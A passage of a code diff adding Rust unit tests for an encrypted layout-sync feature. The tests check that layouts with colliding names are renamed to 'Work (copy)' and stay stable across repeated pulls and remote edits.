+        let ob1 = apply_sync(&store_b, &pb1, "pw", None, None).unwrap();
+        assert!(ob1.remote_written);
+        assert_eq!(store_b.get_layout(&lay_b.id).unwrap().name, "Work");
+        assert_eq!(store_b.get_layout(&lay_a.id).unwrap().name, "Work (copy)");
+
+        // Immediate re-prepare on B must report zero changes and stay "Work (copy)".
+        let pb_idle = prepare_sync(
+            &store_b,
+            &SyncOptions {
+                sync_path: &sync_file,
+                state_dir: &dir_b,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        assert!(!pb_idle.has_changes());
+        assert_eq!(store_b.get_layout(&lay_a.id).unwrap().name, "Work (copy)");
+
+        // Pure PullToLocal case: craft remote where remote has a distinct-ID layout named "Work"
+        // (no local pushes) and pull onto Store C which already synced a different layout named
+        // "Work". Remote must be rewritten with "Work (copy)" and subsequent prepare_sync is clean.
+        let store_c = open_test_store();
+        let dir_c = tmp.path().join("c");
+        std::fs::create_dir_all(&dir_c).unwrap();
+        let sync_pure = tmp.path().join("pure_pull_collision.nekosync");
+        let lay_c = store_c
+            .create_layout(
+                "Work",
+                LayoutNode::Leaf(PaneTemplate::local(Some("/work-c".into()), None)),
+            )
+            .unwrap();
+        let pc1 = prepare_sync(
+            &store_c,
+            &SyncOptions {
+                sync_path: &sync_pure,
+                state_dir: &dir_c,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        apply_sync(&store_c, &pc1, "pw", None, None).unwrap();
+
+        let (hdr, _st) = inspect_sync_header(&sync_pure).unwrap();
+        let env = parse_envelope(&std::fs::read(&sync_pure).unwrap()).unwrap();
+        let mut doc = open_envelope(&env, "pw").unwrap();
+        let mut colliding_remote = lay_a.clone();
+        colliding_remote.name = "Work".into();
+        doc.layouts.push(colliding_remote);
+        let next_env = seal_envelope(
+            &doc,
+            hdr.revision + 1,
+            1_700_000_100_000,
+            "dev-other",
+            "pw",
+            WEAK,
+        )
+        .unwrap();
+        std::fs::write(&sync_pure, serde_json::to_vec(&next_env).unwrap()).unwrap();
+
+        let pc2 = prepare_sync(
+            &store_c,
+            &SyncOptions {
+                sync_path: &sync_pure,
+                state_dir: &dir_c,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        assert_eq!(pc2.push_count(), 0);
+        assert_eq!(pc2.pull_count(), 1);
+        let oc2 = apply_sync(&store_c, &pc2, "pw", None, None).unwrap();
+        assert!(oc2.remote_written);
+        assert_eq!(store_c.get_layout(&lay_c.id).unwrap().name, "Work");
+        assert_eq!(store_c.get_layout(&lay_a.id).unwrap().name, "Work (copy)");
+
+        let pc3 = prepare_sync(
+            &store_c,
+            &SyncOptions {
+                sync_path: &sync_pure,
+                state_dir: &dir_c,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        assert!(!pc3.has_changes());
+        assert_eq!(store_c.get_layout(&lay_a.id).unwrap().name, "Work (copy)");
+
+        // Even if remote modifies lay_a's tree while still sending name="Work", self_id keeps it at
+        // "Work (copy)" rather than escalating to "Work (copy 2)".
+        let (hdr2, _) = inspect_sync_header(&sync_pure).unwrap();
+        let env2 = parse_envelope(&std::fs::read(&sync_pure).unwrap()).unwrap();
+        let mut doc2 = open_envelope(&env2, "pw").unwrap();
+        for l in &mut doc2.layouts {
+            if l.id == lay_a.id {
+                l.name = "Work".into();
+                l.tree = LayoutNode::Leaf(PaneTemplate::local(Some("/work-a-v2".into()), None));
+            }
+        }
+        let next_env2 = seal_envelope(
+            &doc2,
+            hdr2.revision + 1,
+            1_700_000_200_000,
+            "dev-other",
+            "pw",
+            WEAK,
+        )
+        .unwrap();
+        std::fs::write(&sync_pure, serde_json::to_vec(&next_env2).unwrap()).unwrap();
+
+        let pc4 = prepare_sync(
+            &store_c,
+            &SyncOptions {
+                sync_path: &sync_pure,
+                state_dir: &dir_c,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        apply_sync(&store_c, &pc4, "pw", None, None).unwrap();
+        assert_eq!(store_c.get_layout(&lay_a.id).unwrap().name, "Work (copy)");
+        let pc5 = prepare_sync(
+            &store_c,
+            &SyncOptions {
+                sync_path: &sync_pure,
+                state_dir: &dir_c,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        assert!(!pc5.has_changes());
     }
 }
